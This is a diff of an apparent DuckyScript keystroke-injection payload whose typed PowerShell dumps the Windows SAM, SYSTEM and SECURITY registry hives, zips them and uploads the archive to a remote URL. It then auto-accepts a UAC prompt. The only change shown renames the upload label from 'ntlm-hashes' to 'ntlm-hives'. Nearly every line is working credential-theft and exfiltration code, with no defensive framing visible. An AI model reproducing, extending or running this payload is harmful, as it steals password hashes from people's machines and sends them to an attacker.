@@ -19,7 +19,7 @@ STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TE
 STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;reg save HKLM\SAM ($o+'\SAM') /y|Out-Null;reg
 STRING  save HKLM\SYSTEM ($o+'\SYSTEM') /y|Out-Null;reg save HKLM\SECURITY ($o+'\SECURITY')
 STRING  /y|Out-Null;Compress-Archive -Path (Get-ChildItem ($o+'\*')|%{$_.FullName}) -DestinationPath
-STRING  ($env:TEMP+'\h.zip') -Force;UD ($env:TEMP+'\h.zip') 'ntlm-hashes'"
+STRING  ($env:TEMP+'\h.zip') -Force;UD ($env:TEMP+'\h.zip') 'ntlm-hives'"
 ENTER
 DELAY 2500
 ALT y
